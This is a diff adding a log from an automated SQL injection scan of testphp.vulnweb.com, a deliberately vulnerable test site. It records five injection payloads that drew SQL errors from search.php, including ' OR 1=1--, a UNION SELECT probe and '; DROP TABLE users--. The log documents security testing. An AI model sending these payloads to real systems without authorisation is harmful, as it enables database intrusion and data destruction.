@@ -1,0 +1,47 @@
+2026-03-06 03:47:44,637 - INFO - ============================================================
+2026-03-06 03:47:44,638 - INFO - Starting SQL injection scan on: http://testphp.vulnweb.com
+2026-03-06 03:47:46,813 - INFO - Detected 1 forms on http://testphp.vulnweb.com
+2026-03-06 03:47:46,814 - INFO - Testing form 1/1 - Method: post, Action: search.php?test=query
+2026-03-06 03:47:47,722 - WARNING - VULNERABILITY FOUND!
+2026-03-06 03:47:47,722 - WARNING -   URL: http://testphp.vulnweb.com/search.php?test=query
+2026-03-06 03:47:47,723 - WARNING -   Payload: '
+2026-03-06 03:47:47,724 - WARNING -   Error detected: you have an error in your sql syntax
+2026-03-06 03:47:49,359 - WARNING - VULNERABILITY FOUND!
+2026-03-06 03:47:49,360 - WARNING -   URL: http://testphp.vulnweb.com/search.php?test=query
+2026-03-06 03:47:49,361 - WARNING -   Payload: ' OR 1=1--
+2026-03-06 03:47:49,361 - WARNING -   Error detected: you have an error in your sql syntax
+2026-03-06 03:47:51,004 - WARNING - VULNERABILITY FOUND!
+2026-03-06 03:47:51,004 - WARNING -   URL: http://testphp.vulnweb.com/search.php?test=query
+2026-03-06 03:47:51,005 - WARNING -   Payload: ' UNION SELECT NULL--
+2026-03-06 03:47:51,005 - WARNING -   Error detected: you have an error in your sql syntax
+2026-03-06 03:47:51,786 - WARNING - VULNERABILITY FOUND!
+2026-03-06 03:47:51,787 - WARNING -   URL: http://testphp.vulnweb.com/search.php?test=query
+2026-03-06 03:47:51,788 - WARNING -   Payload: '; DROP TABLE users--
+2026-03-06 03:47:51,788 - WARNING -   Error detected: you have an error in your sql syntax
+2026-03-06 03:47:52,236 - WARNING - VULNERABILITY FOUND!
+2026-03-06 03:47:52,236 - WARNING -   URL: http://testphp.vulnweb.com/search.php?test=query
+2026-03-06 03:47:52,237 - WARNING -   Payload: admin'--
+2026-03-06 03:47:52,238 - WARNING -   Error detected: you have an error in your sql syntax
+2026-03-06 03:47:52,814 - INFO - ============================================================
+2026-03-06 03:47:52,815 - CRITICAL - SCAN COMPLETE: 5 vulnerabilities found!
+2026-03-06 03:47:52,815 - CRITICAL - Vulnerability #1:
+2026-03-06 03:47:52,815 - CRITICAL -   URL: http://testphp.vulnweb.com/search.php?test=query
+2026-03-06 03:47:52,816 - CRITICAL -   Method: post
+2026-03-06 03:47:52,816 - CRITICAL -   Payload: '
+2026-03-06 03:47:52,817 - CRITICAL - Vulnerability #2:
+2026-03-06 03:47:52,817 - CRITICAL -   URL: http://testphp.vulnweb.com/search.php?test=query
+2026-03-06 03:47:52,817 - CRITICAL -   Method: post
+2026-03-06 03:47:52,818 - CRITICAL -   Payload: ' OR 1=1--
+2026-03-06 03:47:52,818 - CRITICAL - Vulnerability #3:
+2026-03-06 03:47:52,819 - CRITICAL -   URL: http://testphp.vulnweb.com/search.php?test=query
+2026-03-06 03:47:52,819 - CRITICAL -   Method: post
+2026-03-06 03:47:52,820 - CRITICAL -   Payload: ' UNION SELECT NULL--
+2026-03-06 03:47:52,820 - CRITICAL - Vulnerability #4:
+2026-03-06 03:47:52,821 - CRITICAL -   URL: http://testphp.vulnweb.com/search.php?test=query
+2026-03-06 03:47:52,822 - CRITICAL -   Method: post
+2026-03-06 03:47:52,822 - CRITICAL -   Payload: '; DROP TABLE users--
+2026-03-06 03:47:52,823 - CRITICAL - Vulnerability #5:
+2026-03-06 03:47:52,823 - CRITICAL -   URL: http://testphp.vulnweb.com/search.php?test=query
+2026-03-06 03:47:52,823 - CRITICAL -   Method: post
+2026-03-06 03:47:52,824 - CRITICAL -   Payload: admin'--
+2026-03-06 03:47:52,824 - INFO - ============================================================
